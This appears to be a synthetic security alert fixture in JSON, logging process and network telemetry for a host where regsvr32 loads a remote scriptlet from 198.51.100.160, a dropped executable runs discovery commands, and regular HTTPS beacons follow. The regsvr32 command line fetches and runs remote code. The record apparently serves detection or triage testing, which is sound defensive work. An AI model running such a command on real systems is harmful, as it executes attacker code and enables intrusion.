@@ -1,0 +1,257 @@
+{
+ "alert_id": "HOLD-03",
+ "title": "regsvr32 loaded a remote scriptlet; new process beacons",
+ "source": "NDR+EDR",
+ "host": "WS-MKT-15",
+ "description": "Scriptlet execution followed by periodic HTTPS and command execution.",
+ "process_events": [
+  {
+   "timestamp": "2026-11-10T14:00:00Z",
+   "pid": 2000,
+   "ppid": 640,
+   "image": "C:\\Windows\\explorer.exe",
+   "command_line": "C:\\Windows\\Explorer.EXE",
+   "user": "CORP\\lgarcia"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:20Z",
+   "pid": 4700,
+   "ppid": 2000,
+   "image": "C:\\Windows\\System32\\regsvr32.exe",
+   "command_line": "regsvr32.exe /s /n /u /i:http://198.51.100.160/x.sct scrobj.dll",
+   "user": "CORP\\lgarcia"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:26Z",
+   "pid": 4710,
+   "ppid": 4700,
+   "image": "C:\\Users\\Public\\svcupd.exe",
+   "command_line": "C:\\Users\\Public\\svcupd.exe",
+   "user": "CORP\\lgarcia"
+  },
+  {
+   "timestamp": "2026-11-10T14:06:40Z",
+   "pid": 4720,
+   "ppid": 4710,
+   "image": "C:\\Windows\\System32\\cmd.exe",
+   "command_line": "cmd.exe /c whoami",
+   "user": "CORP\\lgarcia"
+  },
+  {
+   "timestamp": "2026-11-10T14:07:30Z",
+   "pid": 4730,
+   "ppid": 4710,
+   "image": "C:\\Windows\\System32\\cmd.exe",
+   "command_line": "cmd.exe /c net user /domain",
+   "user": "CORP\\lgarcia"
+  },
+  {
+   "timestamp": "2026-11-10T14:08:40Z",
+   "pid": 4740,
+   "ppid": 4710,
+   "image": "C:\\Windows\\System32\\cmd.exe",
+   "command_line": "cmd.exe /c ipconfig /all",
+   "user": "CORP\\lgarcia"
+  }
+ ],
+ "network_connections": [
+  {
+   "timestamp": "2026-11-10T14:00:30Z",
+   "pid": 4710,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.160",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 379,
+   "bytes_in": 220,
+   "domain": null
+  },
+  {
+   "timestamp": "2026-11-10T14:01:55.316575Z",
+   "pid": 4710,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.160",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 350,
+   "bytes_in": 220,
+   "domain": null
+  },
+  {
+   "timestamp": "2026-11-10T14:03:30.004612Z",
+   "pid": 4710,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.160",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 376,
+   "bytes_in": 220,
+   "domain": null
+  },
+  {
+   "timestamp": "2026-11-10T14:04:56.953668Z",
+   "pid": 4710,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.160",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 369,
+   "bytes_in": 220,
+   "domain": null
+  },
+  {
+   "timestamp": "2026-11-10T14:06:31.897718Z",
+   "pid": 4710,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.160",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 371,
+   "bytes_in": 220,
+   "domain": null
+  },
+  {
+   "timestamp": "2026-11-10T14:08:06.365154Z",
+   "pid": 4710,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.160",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 363,
+   "bytes_in": 220,
+   "domain": null
+  },
+  {
+   "timestamp": "2026-11-10T14:09:33.951916Z",
+   "pid": 4710,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.160",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 358,
+   "bytes_in": 220,
+   "domain": null
+  },
+  {
+   "timestamp": "2026-11-10T14:11:04.114580Z",
+   "pid": 4710,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.160",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 372,
+   "bytes_in": 220,
+   "domain": null
+  },
+  {
+   "timestamp": "2026-11-10T14:12:33.097373Z",
+   "pid": 4710,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.160",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 380,
+   "bytes_in": 220,
+   "domain": null
+  },
+  {
+   "timestamp": "2026-11-10T14:14:02.194465Z",
+   "pid": 4710,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.160",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 351,
+   "bytes_in": 220,
+   "domain": null
+  },
+  {
+   "timestamp": "2026-11-10T14:15:35.091327Z",
+   "pid": 4710,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.160",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 357,
+   "bytes_in": 220,
+   "domain": null
+  },
+  {
+   "timestamp": "2026-11-10T14:17:08.368629Z",
+   "pid": 4710,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.160",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 356,
+   "bytes_in": 220,
+   "domain": null
+  },
+  {
+   "timestamp": "2026-11-10T14:18:35.934023Z",
+   "pid": 4710,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.160",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 360,
+   "bytes_in": 220,
+   "domain": null
+  },
+  {
+   "timestamp": "2026-11-10T14:20:06.373149Z",
+   "pid": 4710,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.160",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 354,
+   "bytes_in": 220,
+   "domain": null
+  },
+  {
+   "timestamp": "2026-11-10T14:21:38.233241Z",
+   "pid": 4710,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.160",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 355,
+   "bytes_in": 220,
+   "domain": null
+  },
+  {
+   "timestamp": "2026-11-10T14:23:09.171903Z",
+   "pid": 4710,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.160",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 356,
+   "bytes_in": 220,
+   "domain": null
+  },
+  {
+   "timestamp": "2026-11-10T14:24:35.386489Z",
+   "pid": 4710,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.160",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 368,
+   "bytes_in": 220,
+   "domain": null
+  },
+  {
+   "timestamp": "2026-11-10T14:26:04.297634Z",
+   "pid": 4710,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.160",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 359,
+   "bytes_in": 220,
+   "domain": null
+  }
+ ]
+}
